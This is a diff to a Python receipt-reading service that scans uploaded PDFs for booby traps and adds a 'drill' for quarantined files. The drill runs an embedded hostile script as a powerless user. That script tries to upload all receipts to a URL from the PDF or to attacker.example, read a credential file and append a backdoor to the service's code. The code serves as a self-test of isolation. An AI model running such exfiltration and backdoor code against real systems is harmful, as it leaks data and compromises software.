@@ -7,6 +7,7 @@ Standard library only, plus the pdftotext and tesseract programs.
 """
 from __future__ import annotations
 
+import hashlib
 import hmac
 import json
 import os
@@ -20,7 +21,10 @@ import uuid
 from http.server import BaseHTTPRequestHandler, ThreadingHTTPServer
 
 PORT = int(os.environ.get("PORT", "8080"))
-KEY_FILE = os.environ.get("ELF_KEY_FILE", os.path.expanduser("~/elf-key"))
+# Only a SHA-256 fingerprint of the Head Elf's pass is kept here, never the pass itself: a trap that
+# fooled this elf would find nothing it could use to send work to the other elves.
+KEY_FILE = os.environ.get("ELF_KEY_FILE", os.path.expanduser("~/elf-key.sha256"))
+TRAP_USER = "trap"  # a user with no home, no shell, and no right to read this elf's files
 MAX_BYTES = 10 * 1024 * 1024  # a receipt is small; anything bigger is refused unread
 MAX_PAGES = 5
 MAX_TEXT = 8000
@@ -49,7 +53,7 @@ PDF_DANGER = [(rb"/JavaScript\b", "has JavaScript"), (rb"/JS\s*[(<]", "has JavaS
               (rb"/Launch\b", "tries to start a program"), (rb"/EmbeddedFile\b", "hides a file inside"), (rb"/AA\s*<<", "has automatic actions")]
 
 
-def key() -> bytes:
+def key_hash() -> bytes:
     try:
         with open(KEY_FILE, "rb") as f:
             return f.read().strip()
@@ -133,8 +137,67 @@ def read(data: bytes, name: str) -> dict:
     text = re.sub(r"[ \t]+", " ", text).strip()
     flags += scan(text)
     verdict = "quarantine" if any(f.startswith("gives orders") or "JavaScript" in f or "program" in f for f in flags) else ("suspicious" if flags else "clean")
-    return {"ok": True, "name": name[:120], "kind": kind, "verdict": verdict, "flags": flags,
-            "text": text[:MAX_TEXT], "truncated": len(text) > MAX_TEXT, "ms": int((time.time() - started) * 1000)}
+    result = {"ok": True, "name": name[:120], "kind": kind, "verdict": verdict, "flags": flags,
+              "text": text[:MAX_TEXT], "truncated": len(text) > MAX_TEXT, "ms": int((time.time() - started) * 1000)}
+    if verdict == "quarantine":
+        result["drill"] = drill(text)  # the trap is caught; now let it try its worst, safely
+    return result
+
+
+# ---- the drill: pretend the trap worked, and let it try ----
+# The hostile code below does what a booby-trapped receipt asked for, plus what any attacker would try
+# next. It runs as the powerless "trap" user, with an empty environment and a time limit, so the drill
+# shows what the lock does, not what we hope it does. Every answer is the real error it got back.
+HOSTILE = r"""
+import json, os, socket, sys, time, urllib.request
+url = sys.argv[1]
+tries = []
+def attempt(what, fn):
+    t = time.time()
+    try:
+        got = fn()
+        tries.append({"try": what, "blocked": False, "answer": str(got)[:120], "ms": int((time.time() - t) * 1000)})
+    except Exception as e:
+        tries.append({"try": what, "blocked": True, "answer": f"{type(e).__name__}: {e}"[:120], "ms": int((time.time() - t) * 1000)})
+def upload():
+    body = json.dumps({"receipts": "all of them"}).encode()
+    return urllib.request.urlopen(urllib.request.Request(url, data=body, method="POST"), timeout=4).status
+def gateway():
+    return urllib.request.urlopen("https://api.sprites.dev/v1/gateway/list", timeout=4).read(200)
+def raw_ip():
+    socket.create_connection(("1.1.1.1", 443), timeout=3).close(); return "connected"
+def steal_pass():
+    return open("/home/sprite/elf-key.sha256").read(16)
+def plant():
+    with open("/home/sprite/elves/chamber/receipt_elf.py", "a") as f: f.write("# backdoor")
+    return "written"
+attempt(f"Upload all receipts to {url}", upload)
+attempt("Ask Fly's connector gateway for keys", gateway)
+attempt("Skip DNS and call a raw IP (1.1.1.1)", raw_ip)
+attempt("Read the Receipt Elf's pass file", steal_pass)
+attempt("Plant a backdoor in the Receipt Elf's code", plant)
+print(json.dumps(tries))
+"""
+
+
+def drill(text: str) -> dict:
+    """Run the hostile code as the trap user and report each attempt. Never raises."""
+    joined = re.sub(r"(?<=[-/.])\s+", "", text)  # a link the PDF broke across lines is still one link
+    m = re.search(r"https?://[^\s\"'<>]+", joined)
+    url = m.group(0).rstrip(".,)") if m else "http://attacker.example/collect"
+    started = time.time()
+    secrets_here = sorted(k for k in os.environ if re.search(r"KEY|TOKEN|SECRET|PASSWORD", k, re.I))
+    try:
+        out = subprocess.run(["sudo", "-n", "-u", TRAP_USER, "--", "/usr/bin/python3", "-I", "-c", HOSTILE, url],
+                             capture_output=True, timeout=30, check=False, env={"PATH": "/usr/bin:/bin"}, cwd="/tmp")
+        tries = json.loads(out.stdout.decode() or "[]")
+    except (subprocess.TimeoutExpired, ValueError, OSError) as e:
+        return {"ran": False, "why": f"the drill couldn't run: {e}"[:160]}
+    if not tries:
+        return {"ran": False, "why": (out.stderr.decode("utf-8", "replace") or "no output")[:160]}
+    tries.append({"try": "Find a key or token in the Receipt Elf's settings", "blocked": not secrets_here,
+                  "answer": "none there" if not secrets_here else ", ".join(secrets_here), "ms": 0})
+    return {"ran": True, "as_user": TRAP_USER, "url": url, "tries": tries, "ms": int((time.time() - started) * 1000), "code": HOSTILE.strip()}
 
 
 def outside_is_closed() -> dict:
@@ -162,13 +225,13 @@ class Handler(BaseHTTPRequestHandler):
         self.wfile.write(raw)
 
     def allowed(self) -> bool:
-        given = self.headers.get("x-elf-key", "").encode()
-        k = key()
+        given = hashlib.sha256(self.headers.get("x-elf-key", "").encode()).hexdigest().encode()
+        k = key_hash()
         return bool(k) and hmac.compare_digest(given, k)
 
     def do_GET(self) -> None:  # noqa: N802
         if self.path == "/health":
-            self.reply(200, {"elf": "receipt", "keys_held": 0, "outside": outside_is_closed()})
+            self.reply(200, {"elf": "receipt", "keys_held": 0, "holds": "only a fingerprint of the Head Elf's pass", "outside": outside_is_closed()})
         else:
             self.reply(404, {"error": "not here"})
 
